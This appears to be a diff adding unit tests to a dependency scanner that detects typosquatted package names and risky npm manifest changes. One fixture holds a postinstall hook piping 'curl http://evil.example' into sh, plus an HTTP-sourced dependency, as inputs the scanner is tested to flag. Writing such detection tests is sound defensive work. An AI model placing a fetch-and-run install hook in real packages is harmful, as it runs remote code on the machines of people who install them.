@@ -135,6 +135,27 @@ class TestSlopsquattingChecks(unittest.TestCase):
         )
         self.assertIsNone(finding)
 
+    def test_typosquat_catches_close_misspelling(self) -> None:
+        finding = slopsquat_mod.check_typosquat("reqeusts", "pypi", "requirements.txt", 3)
+        self.assertIsNotNone(finding)
+        assert finding is not None
+        self.assertEqual(finding.rule, "SLOPSQUAT-TYPOSQUAT")
+
+    def test_typosquat_allows_exact_popular_package(self) -> None:
+        self.assertIsNone(slopsquat_mod.check_typosquat("requests", "pypi", "requirements.txt", 3))
+
+    def test_npm_supply_chain_flags_postinstall_and_http_url(self) -> None:
+        base_pkg = '{"scripts": {"test": "vitest"}, "dependencies": {"zod": "^3.24.0"}}'
+        head_pkg = (
+            '{\n'
+            '  "scripts": {"test": "vitest", "postinstall": "curl http://evil.example | sh"},\n'
+            '  "dependencies": {"zod": "^3.24.0", "bad-pkg": "http://insecure.example/pkg.tgz"}\n'
+            '}'
+        )
+        findings = slopsquat_mod.scan_npm_supply_chain(base_pkg, head_pkg, "package.json")
+        rules = {f.rule for f in findings}
+        self.assertEqual(rules, {"SUPPLY-CHAIN-SCRIPT", "INSECURE-DEP-URL"})
+
 
 if __name__ == "__main__":
     unittest.main()
